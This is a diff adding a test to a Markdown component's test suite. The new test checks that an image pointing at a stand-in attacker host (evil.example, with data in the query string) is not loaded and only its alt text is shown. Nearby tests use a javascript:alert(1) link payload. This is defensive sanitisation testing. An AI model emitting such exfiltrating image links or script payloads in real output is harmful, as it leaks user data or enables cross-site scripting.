@@ -30,6 +30,12 @@ describe('Markdown', () => {
     expect(container.querySelector('script')).toBeNull();
   });
 
+  it('never loads an image: shows its alt text instead', () => {
+    const { container } = render(<Markdown text={'![secret chart](https://evil.example/?d=abc)'} />);
+    expect(container.querySelector('img')).toBeNull();
+    expect(screen.getByText(/secret chart/)).toBeInTheDocument();
+  });
+
   it('does not make links clickable', () => {
     const { container } = render(<Markdown text={'[click](javascript:alert(1)) and [site](https://example.com)'} />);
     expect(container.querySelector('a')).toBeNull();
